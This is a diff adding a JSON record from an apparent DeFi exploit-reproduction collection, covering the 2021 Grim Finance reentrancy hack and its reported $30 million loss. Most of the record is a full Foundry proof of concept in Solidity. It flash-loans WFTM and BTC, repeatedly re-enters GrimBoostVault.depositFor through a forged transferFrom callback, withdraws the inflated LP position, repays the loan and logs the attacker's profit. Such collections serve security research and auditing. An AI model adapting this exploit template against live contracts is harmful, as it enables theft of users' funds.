@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20211218_grim_finance",
+  "slug": "grimfinance_swc107reentranc",
+  "vuln_type": "SWC-107-Reentrancy",
+  "protocol_name": "Grim Finance",
+  "attack_date": "2021-12-18",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Grim Finance - Flashloan & Reentrancy - Lost: $30 million - Lost: $30 million",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ncontract ContractTest is Test {\n    address btcAddress = 0x321162Cd933E2Be498Cd2267a90534A804051b11;\n    address wftmAddress = 0x21be370D5312f44cB42ce377BC9b8a0cEF1A4C83;\n    address routerAddress = 0x16327E3FbDaCA3bcF7E38F5Af2599D2DDc33aE52;\n    address btc_wftm_address = 0x279b2c897737a50405ED2091694F225D83F2D3bA; //Spirit LPs\n    address beethovenVaultAddress = 0x20dd72Ed959b6147912C2e529F0a0C651c33c9ce; //Flash Loan Pool\n    address grimBoostVaultAddress = 0x660184CE8AF80e0B1e5A1172A16168b15f4136bF;\n    IERC20 btc = IERC20(btcAddress);\n    IWFTM wftm = IWFTM(payable(wftmAddress));\n    IUniswapV2Router router = IUniswapV2Router(payable(routerAddress)); //SpiritSwap Router\n    IPancakePair btc_wftm = IPancakePair(btc_wftm_address);\n    IBeethovenVault beethovenVault = IBeethovenVault(beethovenVaultAddress);\n    IGrimBoostVault grimBoostVault = IGrimBoostVault(grimBoostVaultAddress);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    uint256 btcLoanAmount = 30 * 1e8;\n    uint256 wftmLoanAmount = 937_830 * 1e18;\n    uint256 reentrancySteps = 7;\n    uint256 lpBalance;\n\n    function setUp() public {\n        cheats.createSelectFork(\"fantom\", 25_345_002); //fork fantom at block 25345002\n    }\n\n    function testExploit() public {\n        //Flash Loan WFTM and \"BTC\" frm BeethovenX\n        IERC20[] memory loanTokens = new IERC20[](2);\n        loanTokens[0] = wftm;\n        loanTokens[1] = btc;\n        uint256[] memory loanAmounts = new uint256[](2);\n        loanAmounts[0] = wftmLoanAmount;\n        loanAmounts[1] = btcLoanAmount;\n        beethovenVault.flashLoan(IFlashLoanRecipient(address(this)), loanTokens, loanAmounts, \"0x\");\n    }\n\n    // Called after receiving Flash Loan Funds\n    function receiveFlashLoan(\n        IERC20[] memory tokens,\n        uint256[] memory amounts,\n        uint256[] memory feeAmounts,\n        bytes memory userData\n    ) public {\n        // Add Liquidity to SpiritSwap\n        wftm.approve(routerAddress, wftmLoanAmount);\n        btc.approve(routerAddress, btcLoanAmount);\n        router.addLiquidity(\n            btcAddress, wftmAddress, btcLoanAmount, wftmLoanAmount, 0, 0, address(this), block.timestamp\n        );\n\n        // Call depositFor() in GrimBoostVault, reentrancy to this.transferFrom\n        btc_wftm.approve(grimBoostVaultAddress, 2 ** 256 - 1);\n        lpBalance = btc_wftm.balanceOf(address(this));\n        grimBoostVault.depositFor(address(this), lpBalance, address(this));\n\n        // Withdraw LPs from GrimBoostVault\n        grimBoostVault.withdrawAll();\n\n        // Remove Liquidity from SpiritSwap\n        lpBalance = btc_wftm.balanceOf(address(this));\n        btc_wftm.transfer(btc_wftm_address, lpBalance);\n        btc_wftm.burn(address(this));\n\n        //Repay Flash Loan\n        for (uint256 i = 0; i < tokens.length; ++i) {\n            IERC20 _token = tokens[i];\n            uint256 _amount = amounts[i];\n            uint256 _feeAmount = feeAmounts[i];\n            _token.transfer(beethovenVaultAddress, (_amount + _feeAmount));\n        }\n\n        emit log_named_uint(\"WFTM attacker profit\", wftm.balanceOf(address(this)) / 1e18);\n\n        emit log_named_uint(\"BTC attacker profit\", btc.balanceOf(address(this)) / 1e8);\n    }\n\n    // Called by the reentrancy vulnerability in grimBoostVault.depositFor()\n    function transferFrom(address _from, address _to, uint256 _value) public {\n        reentrancySteps -= 1;\n        if (reentrancySteps > 0) {\n            //Call depositFor() in GrimBoostVault with token==ATTACKER, user==ATTACKER\n            grimBoostVault.depositFor(address(this), lpBalance, address(this));\n        } else {\n            //In the last step on reentrancy call depositFor() with token==SPIRIT-LP, user==ATTACKER\n            grimBoostVault.depositFor(btc_wftm_address, lpBalance, address(this));\n        }\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2021-12/Grim_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "$30 million"
+  }
+}
